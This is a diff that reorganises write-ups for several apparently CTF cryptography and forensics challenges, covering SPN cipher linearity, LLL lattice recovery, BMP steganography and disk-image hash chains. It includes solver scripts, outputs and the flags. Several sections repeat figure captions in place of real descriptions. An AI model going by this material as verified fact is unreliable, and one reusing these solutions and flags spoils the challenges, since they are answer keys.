+Container Integrity Checks: Always validate container magic bytes, explicit length prefixes (uint32le), and SHA-256 digests in read-only mode before parsing embedded JSON or binary payloads.
 
 ## Verified Flag
 ```text
@@ -3091,21 +3387,27 @@ Systematic Cryptography analysis and verification resolved The Vaccine Courier.
 - **Techniques:** AES-GCM, GF(2) / Linear Algebra, ELF / Binary RE
 
 ## Challenge Description
-> 
+> Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): GF(2) Linearity Breakdown, KPA Key Cancellation & Gauss-Jordan Key Recovery. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
 File: Artifact required
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): GF(2) Linearity Breakdown, KPA Key Cancellation & Gauss-Jordan Key Recovery. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
-## Core Mechanism / Vulnerability / Math
-Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): GF(2) Linearity Breakdown, KPA Key Cancellation & Gauss-Jordan Key Recovery. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
+**Core Mechanism:** Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): GF(2) Linearity Breakdown, KPA Key Cancellation & Gauss-Jordan Key Recovery. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
-## Step-by-Step Execution
-1. VANTAGE: Approach-First Algebraic Cryptanalysis: GF(2)-Linear S-Box Reduction, Known-Plaintext CTR Key Cancellation & Full 128-Bit Key Recovery via Gauss-Jordan Elimination
-2. Executive Summary: VANTAGE implements a custom 128-bit, 10-round SPN block cipher in CTR mode (cipher.py) and provides a captured nonce plus a 76-byte (4.75-block) ciphertext in output.txt.
-3. Known-Plaintext Keystream & Key Recovery Workflow: 4.1 Step 1 — Keystream Recovery via Known Header (0 Key Queries) The first 16 bytes of plaintext are known to be P0 = b'vantage-markets:'.
-4. Remediation Notes: Enforce Nonlinear Confusion: Replace GF(2)-linear byte transforms (_rotl8(gmul(x, c), k)) with a genuinely nonlinear S-box (such as finite-field inversion x^(-1) in GF(2^8) followed by an affine transform, as in AES) so...
+## Chronological Investigation & Execution
+### Step 1: VANTAGE
+Approach-First Algebraic Cryptanalysis: GF(2)-Linear S-Box Reduction, Known-Plaintext CTR Key Cancellation & Full 128-Bit Key Recovery via Gauss-Jordan Elimination
+
+### Step 2: Executive Summary
+VANTAGE implements a custom 128-bit, 10-round SPN block cipher in CTR mode (cipher.py) and provides a captured nonce plus a 76-byte (4.75-block) ciphertext in output.txt.
+
+### Step 3: Known-Plaintext Keystream & Key Recovery Workflow
+4.1 Step 1 — Keystream Recovery via Known Header (0 Key Queries) The first 16 bytes of plaintext are known to be P0 = b'vantage-markets:'. XORing P0 with the first 16-byte ciphertext block C0 directly yields the block-0 keystream KS0 = C0 ^ P0 = E_K(X0), where X0 = (nonce || 0).
+
+### Step 4: Remediation Notes
+Enforce Nonlinear Confusion: Replace GF(2)-linear byte transforms (_rotl8(gmul(x, c), k)) with a genuinely nonlinear S-box (such as finite-field inversion x^(-1) in GF(2^8) followed by an affine transform, as in AES) so rounds cannot collapse into A*X ^ B*K ^ C.
 
 ## Verified Flag
 ```text
@@ -3130,24 +3432,18 @@ Systematic Cryptography analysis and verification resolved VANTAGE.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/when%20the%20network%20went%20dark)
 
-## Challenge Overview & Triage
-The challenge generated twelve modular captures containing noisy linear observations of hidden structured profiles. The objective was to recover the shared hidden profile space and secret matrices from the captures, reconstruct the canonical strain vectors, derive the encryption key, and authenticate and decrypt the final transmission. The supplied generator uses twelve distinct prime moduli and generates a common set of 144 hidden profiles. Each capture omits a subset of profile indices, while retaining noisy modular linear combinations involving a per-capture secret matrix and a shared structured profile matrix.
+## Triage & Core Vulnerability Summary
+The challenge generated twelve modular captures containing noisy linear observations of hidden structured profiles. The objective was to recover the shared hidden profile space and secret matrices from the captures, reconstruct the canonical strain vectors, derive the encryption key, and authenticate and decrypt the final transmission. The supplied generator uses twelve distinct prime moduli and generates a common set of 144 hidden profiles.
 
 Inspection of `cordyceps.py` establishes the challenge parameters: The generator creates twelve captures, one for each modulus in `Q`. Each capture contains rows of the form: where `t` is a profile index, `g` is a multiplier, `a` is a 38-element vector, and `b` is a six-element modular observation. The hidden profile is constructed from six small values and derived products: Each profile therefore has thirteen structured entries. The observation equation combines a random 38-dimensional component with a contribution from the structured profile and a 13-by-6 secret matrix.
 
-## Core Mechanism / Vulnerability / Math
-For each modulus `q`, the generator creates two secret matrices: - `S`: 38 × 6 - `E`: 13 × 6 For each retained profile index `t`, it samples a random 38-element vector `a` and a multiplier `g`, then calculates each output component as: The same hidden profile set `H` is reused across all twelve captures, while the matrices are generated separately for each modulus. This shared structure makes a combined lattice-recovery approach possible. The recovered solution methodology combined all twelve modular captures into a common lattice and applied LLL lattice reduction to recover the shared hidden profile space.
+**Core Mechanism:** For each modulus `q`, the generator creates two secret matrices: - `S`: 38 × 6 - `E`: 13 × 6 For each retained profile index `t`, it samples a random 38-element vector `a` and a multiplier `g`, then calculates each output component as: The same hidden profile set `H` is reused across all twelve captures, while the matrices are generated separately for each modulus. This shared structure makes a combined lattice-recovery approach possible.
 
-## Step-by-Step Execution
-1. Inspect the generator and capture structure.: The supplied files were `cordyceps.py` and `recovered_signal.json`. The generator established the dimensions, modulus list, profile construction, modular observation equation and transmission format.
-2. Combine the twelve modular captures.: Observations from all twelve moduli were combined into a common lattice. This exploited the shared hidden profile structure across captures rather than treating each modular system independently.
-3. Apply LLL and recover the shared hidden profile space.: LLL lattice reduction was applied to recover the shared profile space. The six canonical strain vectors were reconstructed from that result. Exact LLL output and solver implementation: Unavailable.
-4. Reconstruct the secret matrices.: The recovered profile information was used to reconstruct all twelve secret matrices, corresponding to the twelve modular captures. Intermediate matrix dumps: Unavailable.
-5. Regenerate the encryption key.: The recovered matrices and sorted canonical strain vectors were serialized using compact JSON and hashed with the `CORDYCEPS/2` domain-separation prefix, exactly as implemented by `encode_key()`.
-6. Decrypt and authenticate the transmission.: The nonce and ciphertext were used to regenerate the SHAKE-256 stream and recover the plaintext. The HMAC-SHA256 tag was recomputed over the `verify` prefix, nonce and ciphertext.
+## Chronological Investigation & Execution
+### Step 1: Inspect the generator and capture structure.
+The supplied files were `cordyceps.py` and `recovered_signal.json`. The generator established the dimensions, modulus list, profile construction, modular observation equation and transmission format.
 
-## Scripts & Terminal Output Proof
-### `cordyceps.py`
+*Script (`cordyceps.py`):*
 ```python
 import hashlib
 import hmac
@@ -3226,13 +3522,31 @@ if __name__ == "__main__":
     print(json.dumps(generate(flag), separators=(",", ":")))
 ```
 
-## Evidence & Screenshots
-- Archive Checksums (`./evidence/when-the-network-went-dark/01-archive-checksums.png`)
-- Capture Inspection (`./evidence/when-the-network-went-dark/01-capture-inspection.png`)
-- Generator Params Profile (`./evidence/when-the-network-went-dark/02-generator-params-profile.png`)
-- Seal Generate Logic (`./evidence/when-the-network-went-dark/03-seal-generate-logic.png`)
-- Recovered Signal Summary (`./evidence/when-the-network-went-dark/04-recovered-signal-summary.png`)
-- Recorded Flag Length Check (`./evidence/when-the-network-went-dark/05-recorded-flag-length-check.png`)
+- Screenshot: Archive Checksums (`./evidence/when-the-network-went-dark/01-archive-checksums.png`)
+- Screenshot: Capture Inspection (`./evidence/when-the-network-went-dark/01-capture-inspection.png`)
+
+### Step 2: Combine the twelve modular captures.
+Observations from all twelve moduli were combined into a common lattice. This exploited the shared hidden profile structure across captures rather than treating each modular system independently. **Exact lattice basis construction and reduction commands:** Unavailable.
+
+- Screenshot: Generator Params Profile (`./evidence/when-the-network-went-dark/02-generator-params-profile.png`)
+
+### Step 3: Apply LLL and recover the shared hidden profile space.
+LLL lattice reduction was applied to recover the shared profile space. The six canonical strain vectors were reconstructed from that result. **Exact LLL output and solver implementation:** Unavailable.
+
+- Screenshot: Seal Generate Logic (`./evidence/when-the-network-went-dark/03-seal-generate-logic.png`)
+
+### Step 4: Reconstruct the secret matrices.
+The recovered profile information was used to reconstruct all twelve secret matrices, corresponding to the twelve modular captures. **Intermediate matrix dumps:** Unavailable.
+
+- Screenshot: Recovered Signal Summary (`./evidence/when-the-network-went-dark/04-recovered-signal-summary.png`)
+
+### Step 5: Regenerate the encryption key.
+The recovered matrices and sorted canonical strain vectors were serialized using compact JSON and hashed with the `CORDYCEPS/2` domain-separation prefix, exactly as implemented by `encode_key()`.
+
+- Screenshot: Recorded Flag Length Check (`./evidence/when-the-network-went-dark/05-recorded-flag-length-check.png`)
+
+### Step 6: Decrypt and authenticate the transmission.
+The nonce and ciphertext were used to regenerate the SHAKE-256 stream and recover the plaintext. The HMAC-SHA256 tag was recomputed over the `verify` prefix, nonce and ciphertext. The recovered result reports that the computed HMAC-SHA256 exactly matched the authentication tag.
 
 ## Verified Flag
 ```text
@@ -3240,7 +3554,7 @@ BYPASS{the_infection_outlived_the_network_bb44fd920c4bb893a5893dbd70065310}
 ```
 
 ## Takeaway
-Deterministic verification across all Cryptography layers recovered When the Network Went Dark.
+Deterministic verification across all Cryptography stages recovered When the Network Went Dark.
 
 ---
 
@@ -3255,34 +3569,30 @@ Deterministic verification across all Cryptography layers recovered When the Net
 - **Techniques:** AES-GCM, Lattice / LLL, RSA, GF(2) / Linear Algebra
 
 ## Challenge Description
-> A Photograph for Sarah Among the belongings left behind in an abandoned house, Joel finds a contact sheet with paired photographs. Several of the exposures look distorted, while others have tiny differences that seem deliberate. Someone used the surviving image record to preserve a message that could not safely be written on paper.
+> **A Photograph for Sarah** Among the belongings left behind in an abandoned house, Joel finds a contact sheet with paired photographs. Several of the exposures look distorted, while others have tiny differences that seem deliberate. Someone used the surviving image record to preserve a message that could not safely be written on paper.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/A%20Photograph%20of%20Sarah)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 The objective is to recover a hidden flag from a multi-stage forensic/steganographic BMP file. The image contains an embedded trailing payload (`PHOT4`) holding calibration metadata for 8 paired `19×19` grayscale image panels and a 21-page encrypted notebook (`sealed field notes`). Solving the BMP panels produces the initial 40-byte hex token, which decrypts page 1. Each subsequent page `1..20` is a self-contained algorithmic/forensic puzzle whose exact canonical answer decrypts the next page, culminating in page 21 containing the literal flag.
 
-Inspecting `A_Photograph_for_Sarah.bmp` revealed a major discrepancy between the file size on disk and the BMP header's declared size: - BMP pixel dimensions: `312 × 19` (`24 bpp`), row stride `936` bytes (`312 × 3`, no padding required). - Declared BMP size (`cbSize`): `17,838` bytes (`54`-byte header + `17,784` bytes of pixel data). - Trailing data length: `715,774 - 17,838 = 697,936` bytes. At offset `17838`, the file contains a custom trailer beginning with the magic bytes `b'PHOT4\x00'` followed by a little-endian 32-bit length (`697,926` bytes), which accounts for the entire remainder of the file (`10 + 697926 = 697936` bytes).
+Inspecting `A_Photograph_for_Sarah.bmp` revealed a major discrepancy between the file size on disk and the BMP header's declared size: - BMP pixel dimensions: `312 × 19` (`24 bpp`), row stride `936` bytes (`312 × 3`, no padding required). - Declared BMP size (`cbSize`): `17,838` bytes (`54`-byte header + `17,784` bytes of pixel data). - Trailing data length: `715,774 - 17,838 = 697,936` bytes.
 
-## Core Mechanism / Vulnerability / Math
-1. Stage 0 — Paired BMP Panels: - The `312 × 19` image holds 8 panels left to right, each consisting of a `19×19` reference sub-panel, a 1-column gap, and a `19×19` transformed negative sub-panel (`8 × (19 + 1 + 19) = 312`). - Coordinates are top-left (`y = 0` at top), whereas the BMP has positive height (`19`) and is stored bottom-up (`bmp_y = h - 1 - y`). All RGB channels are equal (`r == g == b`). - For each panel, calibration tuples `[x, y, X, Y]` define unchanged pixels under: - Coordinate transform mod `19`: $X \equiv ax + by + c \pmod{19}$, $Y \equiv dx + ey + f \pmod{19}$.
+**Core Mechanism:** 1. **Stage 0 — Paired BMP Panels:** - The `312 × 19` image holds 8 panels left to right, each consisting of a `19×19` reference sub-panel, a 1-column gap, and a `19×19` transformed negative sub-panel (`8 × (19 + 1 + 19) = 312`). - Coordinates are top-left (`y = 0` at top), whereas the BMP has positive height (`19`) and is stored bottom-up (`bmp_y = h - 1 - y`). All RGB channels are equal (`r == g == b`). - For each panel, calibration tuples `[x, y, X, Y]` define unchanged pixels under: - Coordinate transform mod `19`: X ≡ ax + by + c pmod19, Y ≡ dx + ey + f pmod19.
 
-## Step-by-Step Execution
-1. Page 1 — Shuffled Plate Pairs (BMP Fiducial Lattices): - Evidence: 4 pairs of exposed/reference BMPs + `plate-card.json` (`fiducial_bgr: [[13,249,51],[241,17,74],[42,69,251]]`, `combined_crc32: 721460532`).
-2. Page 2 — Star Plate Similarity Registration: - Evidence: `catalog.json` (1,100 stars), `plate.json` (98 detections, 5 unlabeled fiducials, 60 candidate IDs, `genuine_stars: 42`, `scale_bounds: [0.8, 2.4]`, `matching_tolerance: 4.0`).
-3. Page 3 — Dual-Instrument Affine Integer Model: - Evidence: `calibration.json` (16 feature pairs with 3 faults, 56 gain readings with 5 faults, `gain_options: [2,3,4,5]`, `bias_bounds: [-65,65]`, `quantum: 11`), `instrument-a.json` (48 rows, `bad_count: 25`), `instrument-b.json` (110 rows, `bad_count:...
-4. Page 4 — 7×7 Rotated PPM Mural Jigsaw: - Evidence: `mural-card.json` (`size: 7`, `anchor: 'LV93HWJS'`, `threshold: 228`) and 49 `24×24` P6 PPM tiles. - Method: Extracted clockwise 22-pixel non-corner edges, classified dark exterior edges (all channels `<= 6`), precomputed right/down edge...
-5. Page 5 — Fault-Tolerant GF(2) Affine Binary Encoder: - Evidence: `binary-calibration.json` (`width: 20`, 95 `[input, output]` traces, 47 capture blocks, `max_faults_per_output_bit: 9`).
-6. Page 6 — 3D Survey Frame Network & Beacon Trilateration: - Evidence: `relative-control.json` (frames `F0..F4`, `scales: [1,2,3]`, 78 ties, 10 genuine per pair), `beacon-ranges.json` (35 stations, `genuine_ranges: 17`, `bounds: [-1500,1500]`).
-7. Page 7 — Polynomial Erasure-Coded Shards over GF(257): - Evidence: `rack-card.json` (`field: 257`, `degree: 7`, `value_columns: 20`, `corrupt_per_group: 2`) and 96 binary shards grouped into 8 tags of 12 shards each.
+## Chronological Investigation & Execution
+### Step 1: Page 1 — Shuffled Plate Pairs (BMP Fiducial Lattices)
+- *Evidence:* 4 pairs of exposed/reference BMPs + `plate-card.json` (`fiducial_bgr: [[13,249,51],[241,17,74],[42,69,251]]`, `combined_crc32: 721460532`). - *Method:* Found exact axis-aligned orthogonal integer-pixel basis vectors `(u, v)` per plate with all logical cells `1..15, 1..15` in bounds, tested channel offset `c in {0,1,2}` for...
 
-## Scripts & Terminal Output Proof
-### Command
 ```bash
 ls -la media_1798320745880_c32e8c44.bmp && file media_1798320745880_c32e8c44.bmp
 ```
 
-### Command
+- Screenshot: Bmp Hidden Payload (`./evidence/a-photograph-of-sarah/01-bmp-hidden-payload.png`)
+
+### Step 2: Page 2 — Star Plate Similarity Registration
+- *Evidence:* `catalog.json` (1,100 stars), `plate.json` (98 detections, 5 unlabeled fiducials, 60 candidate IDs, `genuine_stars: 42`, `scale_bounds: [0.8, 2.4]`, `matching_tolerance: 4.0`).
+
 ```python
 import json, hashlib, hmac, base64, struct, zlib
 
@@ -3325,7 +3635,7 @@ def decrypt_and_save(n, prev_answer):
         print(text[:2000])
 ```
 
-### notebook-output.txt
+*Output (notebook-output.txt):*
 ```text
 Notebook pages: 21
 Recovered canonical answers: 20
@@ -3358,10 +3668,24 @@ All 21 notebook pages verified.
 FLAG: BYPASS_CTF{4_m3m0ry_7h3_w0rld_c4nn07_3r453}
 ```
 
-## Evidence & Screenshots
-- Bmp Hidden Payload (`./evidence/a-photograph-of-sarah/01-bmp-hidden-payload.png`)
-- Native Token Recovery (`./evidence/a-photograph-of-sarah/02-native-token-recovery.png`)
-- Notebook Flag Recovery (`./evidence/a-photograph-of-sarah/03-notebook-flag-recovery.png`)
+- Screenshot: Native Token Recovery (`./evidence/a-photograph-of-sarah/02-native-token-recovery.png`)
+
+### Step 3: Page 3 — Dual-Instrument Affine Integer Model
+- *Evidence:* `calibration.json` (16 feature pairs with 3 faults, 56 gain readings with 5 faults, `gain_options: [2,3,4,5]`, `bias_bounds: [-65,65]`, `quantum: 11`), `instrument-a.json` (48 rows, `bad_count: 25`), `instrument-b.json` (110 rows, `bad_count: 37`).
+
+- Screenshot: Notebook Flag Recovery (`./evidence/a-photograph-of-sarah/03-notebook-flag-recovery.png`)
+
+### Step 4: Page 4 — 7×7 Rotated PPM Mural Jigsaw
+- *Evidence:* `mural-card.json` (`size: 7`, `anchor: 'LV93HWJS'`, `threshold: 228`) and 49 `24×24` P6 PPM tiles. - *Method:* Extracted clockwise 22-pixel non-corner edges, classified dark exterior edges (all channels `<= 6`), precomputed right/down edge compatibility (`L1 <= 228` with reversed neighbor edge), and solved via backtracking...
+
+### Step 5: Page 5 — Fault-Tolerant GF(2) Affine Binary Encoder
+- *Evidence:* `binary-calibration.json` (`width: 20`, 95 `[input, output]` traces, 47 capture blocks, `max_faults_per_output_bit: 9`). - *Method:* For each output bit `0..19`, randomly sampled `21` traces and solved over GF(2) for the parity mask and constant bit, accepting solutions with `<= 9` mismatches (all recovered bits had only...
+
+### Step 6: Page 6 — 3D Survey Frame Network & Beacon Trilateration
+- *Evidence:* `relative-control.json` (frames `F0..F4`, `scales: [1,2,3]`, 78 ties, 10 genuine per pair), `beacon-ranges.json` (35 stations, `genuine_ranges: 17`, `bounds: [-1500,1500]`).
+
+### Step 7: Page 7 — Polynomial Erasure-Coded Shards over GF(257)
+- *Evidence:* `rack-card.json` (`field: 257`, `degree: 7`, `value_columns: 20`, `corrupt_per_group: 2`) and 96 binary shards grouped into 8 tags of 12 shards each. - *Method:* Tested all subsets of 8 shards per group, performed Lagrange interpolation mod `257` on column 0 to isolate the 2 corrupt shards, recovered all 20 columns...
 
 ## Verified Flag
 ```text
@@ -3369,7 +3693,7 @@ BYPASS_CTF{4_m3m0ry_7h3_w0rld_c4nn07_3r453}
 ```
 
 ## Takeaway
-Deterministic verification across all Forensics layers recovered A Photograph of Sarah.
+Deterministic verification across all Forensics stages recovered A Photograph of Sarah.
 
 ---
 
@@ -3382,28 +3706,22 @@ Deterministic verification across all Forensics layers recovered A Photograph of
 - **Techniques:** Lattice / LLL, RSA, GF(2) / Linear Algebra, Reed-Solomon / ECC
 
 ## Challenge Description
-> `Ashen_Testament.img` is a custom 512-byte-sector forensic disk image containing two sequential layers: 1. Layer 1 (`ASHN2` / `CLK2` / `HIX2` / `PLF2`): A dual-medium, clock-offset, hash-chained record log (with decoy forks and corrupted...
+> `Ashen_Testament.img` is a custom 512-byte-sector forensic disk image containing two sequential layers: 1. **Layer 1 (`ASHN2` / `CLK2` / `HIX2` / `PLF2`):** A dual-medium, clock-offset, hash-chained record log (with decoy forks and...
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/Ashen%20Testament)
 
-## Challenge Overview & Triage
-`Ashen_Testament.img` is a custom 512-byte-sector forensic disk image containing two sequential layers: 1. Layer 1 (`ASHN2` / `CLK2` / `HIX2` / `PLF2`): A dual-medium, clock-offset, hash-chained record log (with decoy forks and corrupted sectors) that hides a zlib-compressed dispatch token (`DISPATCH-...`). 2. Layer 2 (`PLV4` / `PLX4` / `PLR4`): A 55-stage chained archive where each `PLX4` stream is encrypted by XORing with `SHAKE256("AT" || u32be(sequence) || previous)` and zlib-compressed.
+## Triage & Core Vulnerability Summary
+`Ashen_Testament.img` is a custom 512-byte-sector forensic disk image containing two sequential layers: 1. **Layer 1 (`ASHN2` / `CLK2` / `HIX2` / `PLF2`):** A dual-medium, clock-offset, hash-chained record log (with decoy forks and corrupted sectors) that hides a zlib-compressed dispatch token (`DISPATCH-...`). 2. **Layer 2 (`PLV4` / `PLX4` / `PLR4`):** A 55-stage chained archive where each `PLX4` stream is encrypted by XORing with `SHAKE256("AT" || u32be(sequence) || previous)` and zlib-compressed.
 
-Running `file` and `ls -lh` showed `Ashen_Testament.img` is a `2.3M` raw binary file (`data`). Dumping the first 512 bytes with `xxd -l 512` revealed a custom `ASHN2` header with a 32-byte digest and an inline format specification: Scanning 4-byte sector prefixes across all `4,530` sectors revealed: - `ASHN`: 1 sector (sector `0`) - `CLK2`: 30 sectors (sectors `22`–`1223`, 15 per medium, all CRC32-valid) - `HIX2`: 120 sectors (sectors `7`–`1332`, 5 entries per sequence `0..23`, all CRC32-valid) - `PLF2`: 288 sectors (sectors `5`–`1335`, 240 CRC32-valid = 120 per medium, 48 bad CRC) - `PLV4`: 1 descriptor spanning sectors `1339`–`1340` -...
+Running `file` and `ls -lh` showed `Ashen_Testament.img` is a `2.3M` raw binary file (`data`). Dumping the first 512 bytes with `xxd -l 512` revealed a custom `ASHN2` header with a 32-byte digest and an inline format specification: Scanning 4-byte sector prefixes across all `4,530` sectors revealed: - `ASHN`: 1 sector (sector `0`) - `CLK2`: 30 sectors (sectors `22`–`1223`, 15 per medium, all CRC32-valid) - `HIX2`: 120 sectors (sectors `7`–`1332`, 5 entries per sequence `0..23`, all CRC32-valid) - `PLF2`: 288 sectors (sectors `5`–`1335`, 240 CRC32-valid = 120 per medium, 48 bad CRC) - `PLV4`:...
 
-## Core Mechanism / Vulnerability / Math
-1. Layer 1 (`ASHN2` Chain): - `CLK2` gave `diff = local - reference` constant on 12/15 readings per medium (`+4311` on medium 0, `+6340` on medium 1), with 3 outliers per medium. - `PLF2` timestamps exhibited uniform integer jitter in `[-3, +3]` around `tick + offset` (with `HIX2` ticks spaced by `1200` from `190000` to `217600`). - Testing `SHA256(struct.pack('>HI', seq, tick) + id + prev + ((A + B) XOR prev))` matched 5 complete length-24 chains; only chain 2 ended with the header digest `d476099a08e7d7b90ee997a85f99508132c27156ca891c4192d253d6b1c50f88` and had `'N'` at sequence `23`.
+**Core Mechanism:** 1. **Layer 1 (`ASHN2` Chain):** - `CLK2` gave `diff = local - reference` constant on 12/15 readings per medium (`+4311` on medium 0, `+6340` on medium 1), with 3 outliers per medium. - `PLF2` timestamps exhibited uniform integer jitter in `[-3, +3]` around `tick + offset` (with `HIX2` ticks spaced by `1200` from `190000` to `217600`).
 
-## Step-by-Step Execution
-1. Challenge Overview: `Ashen_Testament.img` is a custom 512-byte-sector forensic disk image containing two sequential layers: 1. Layer 1 (`ASHN2` / `CLK2` / `HIX2` / `PLF2`): A dual-medium, clock-offset, hash-chained record log (with decoy...
-2. Initial Observations: Running `file` and `ls -lh` showed `Ashen_Testament.img` is a `2.3M` raw binary file (`data`). Dumping the first 512 bytes with `xxd -l 512` revealed a custom `ASHN2` header with a 32-byte digest and an inline format...
-3. Technical Analysis: 1. Layer 1 (`ASHN2` Chain): - `CLK2` gave `diff = local - reference` constant on 12/15 readings per medium (`+4311` on medium 0, `+6340` on medium 1), with 3 outliers per medium.
-4. Solution Walkthrough: Step 1: Identify file type, header, and sector layout This confirmed 512-byte big-endian sectors, the `ASHN2` header digest (`d476099a08e7d7b90ee997a85f99508132c27156ca891c4192d253d6b1c50f88`), and the record formats...
-5. Solution Script / Proof of Concept: Core reusable driver used to cache `PLX4` streams, decrypt `SHAKE256` stages, and parse repeated `PLR4` records ([driver.py](file://driver.py)): (Note: Individual stage-solving scripts were executed inline via `python3...
-6. Result: Every one of the 55 stages (`1`–`55`) unlocked and verified cleanly end-to-end against `Ashen_Testament.img`. Stage 55 returned the terminal UTF-8 flag: - `Stage 55` verification output: `=== STAGE 55 TERMINAL ===`...
+## Chronological Investigation & Execution
+### Step 1: Challenge Overview
+`Ashen_Testament.img` is a custom 512-byte-sector forensic disk image containing two sequential layers: 1. **Layer 1 (`ASHN2` / `CLK2` / `HIX2` / `PLF2`):** A dual-medium, clock-offset, hash-chained record log (with decoy forks and corrupted sectors) that...
 
-## Scripts & Terminal Output Proof
-### `recover_dispatch.py`
+*Script (`recover_dispatch.py`):*
 ```python
 import struct, zlib, hashlib
 from pathlib import Path
@@ -3487,7 +3805,12 @@ print("Zlib decompression: PASSED")
 print("\nRecovered dispatch:", dispatch)
 ```
 
-### `driver.py`
+- Screenshot: Disk Image Inspection (`./evidence/ashen-testament/01-disk-image-inspection.png`)
+
+### Step 2: Initial Observations
+Running `file` and `ls -lh` showed `Ashen_Testament.img` is a `2.3M` raw binary file (`data`). Dumping the first 512 bytes with `xxd -l 512` revealed a custom `ASHN2` header with a 32-byte digest and an inline format specification: Scanning 4-byte sector...
+
+*Script (`driver.py`):*
 ```python
 #!/usr/bin/env python3
 import struct, zlib, hashlib, json, sys, os
@@ -3587,7 +3910,26 @@ if __name__ == '__main__':
     inspect(int(sys.argv[1]))
 ```
 
-### `replay_all.py`
+*Output (dispatch-output.txt):*
+```text
+=== HASH-CHAIN RECONSTRUCTION ===
+Recovered clock offsets: {0: 4311, 1: 6340}
+SHA256-verified records: 120
+Trusted chain length: 24
+Terminal digest: d476099a08e7d7b90ee997a85f99508132c27156ca891c4192d253d6b1c50f88
+Data sequences: [3, 9, 17]
+Data chunks: 3
+Zlib decompression: PASSED
+
+Recovered dispatch: DISPATCH-84FB9CCE9CC18DAB6F7C19E1EE1869C4F111ABEA6723CC54
+```
+
+- Screenshot: Sector Clock Calibration (`./evidence/ashen-testament/02-sector-clock-calibration.png`)
+
+### Step 3: Technical Analysis
+1. **Layer 1 (`ASHN2` Chain):** - `CLK2` gave `diff = local - reference` constant on 12/15 readings per medium (`+4311` on medium 0, `+6340` on medium 1), with 3 outliers per medium.
+
+*Script (`replay_all.py`):*
 ```python
 import json
 from pathlib import Path
@@ -3632,21 +3974,7 @@ for seq in range(1,56):
 assert total == 108
 ```
 
-### dispatch-output.txt
-```text
-=== HASH-CHAIN RECONSTRUCTION ===
-Recovered clock offsets: {0: 4311, 1: 6340}
-SHA256-verified records: 120
-Trusted chain length: 24
-Terminal digest: d476099a08e7d7b90ee997a85f99508132c27156ca891c4192d253d6b1c50f88
-Data sequences: [3, 9, 17]
-Data chunks: 3
-Zlib decompression: PASSED
-
-Recovered dispatch: DISPATCH-84FB9CCE9CC18DAB6F7C19E1EE1869C4F111ABEA6723CC54
-```
-
-### solver-output.txt
+*Output (solver-output.txt):*
 ```text
 === PLX4 ARCHIVE REASSEMBLY ===
 Complete streams: 55
@@ -3686,11 +4014,18 @@ Stage 29: 2 records | DECRYPTED
 ... (output truncated; see full log in repo)
 ```
 
-## Evidence & Screenshots
-- Disk Image Inspection (`./evidence/ashen-testament/01-disk-image-inspection.png`)
-- Sector Clock Calibration (`./evidence/ashen-testament/02-sector-clock-calibration.png`)
-- Hash Chain Dispatch (`./evidence/ashen-testament/03-hash-chain-dispatch.png`)
-- Archive Flag Recovery (`./evidence/ashen-testament/04-archive-flag-recovery.png`)
+- Screenshot: Hash Chain Dispatch (`./evidence/ashen-testament/03-hash-chain-dispatch.png`)
+
+### Step 4: Solution Walkthrough
+Step 1: Identify file type, header, and sector layout This confirmed 512-byte big-endian sectors, the `ASHN2` header digest (`d476099a08e7d7b90ee997a85f99508132c27156ca891c4192d253d6b1c50f88`), and the record formats for `CLK2`, `HIX2`, and `PLF2`.
+
+- Screenshot: Archive Flag Recovery (`./evidence/ashen-testament/04-archive-flag-recovery.png`)
+
+### Step 5: Solution Script / Proof of Concept
+Core reusable driver used to cache `PLX4` streams, decrypt `SHAKE256` stages, and parse repeated `PLR4` records ([driver.py](file://driver.py)): *(Note: Individual stage-solving scripts were executed inline via `python3 - <<'EOF'` heredocs against `driver.py`...
+
+### Step 6: Result
+Every one of the 55 stages (`1`–`55`) unlocked and verified cleanly end-to-end against `Ashen_Testament.img`. Stage 55 returned the terminal UTF-8 flag: - `Stage 55` verification output: `=== STAGE 55 TERMINAL ===`...
 
 ## Verified Flag
 ```text
@@ -3698,7 +4033,7 @@ BYPASS_CTF{ashen_testament_f2bb92ca22d2d6683f745cf3da6b7e86}
 ```
 
 ## Takeaway
-Deterministic verification across all Forensics layers recovered Ashen Testament.
+Deterministic verification across all Forensics stages recovered Ashen Testament.
 
 ---
 
@@ -3711,22 +4046,26 @@ Deterministic verification across all Forensics layers recovered Ashen Testament
 - **Techniques:** RSA, Reed-Solomon / ECC, SQLite Forensics, SQLi / Web
 
 ## Challenge Description
-> 
+> 3.1 Read-Only Triage & Three Nested SQLite Volumes Forensic hygiene begins by opening Boston_Ash_Archive.sqlite strictly in read-only mode (or working on verified copies) so original timestamps, WAL/journal artifacts, and carved fragments remain untouched.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/boston-ash-archive)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 3.1 Read-Only Triage & Three Nested SQLite Volumes Forensic hygiene begins by opening Boston_Ash_Archive.sqlite strictly in read-only mode (or working on verified copies) so original timestamps, WAL/journal artifacts, and carved fragments remain untouched. Enumerating all tables, hidden metadata entries, and embedded binary blobs reveals three nested SQLite volumes that must be reconstructed in order: Volume 1 (GF(256) Reed-Solomon): Damaged archive sectors are repaired using GF(256) Reed-Solomon decoding, restoring a valid SQLite header and...
 
 Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): Nested SQLite Volumes, sealed_evidence & 20-Stage PLR4 Chain. Figure 5.2 — User-Provided V
 
-## Core Mechanism / Vulnerability / Math
-3.1 Read-Only Triage & Three Nested SQLite Volumes Forensic hygiene begins by opening Boston_Ash_Archive.sqlite strictly in read-only mode (or working on verified copies) so original timestamps, WAL/journal artifacts, and carved fragments remain untouched.
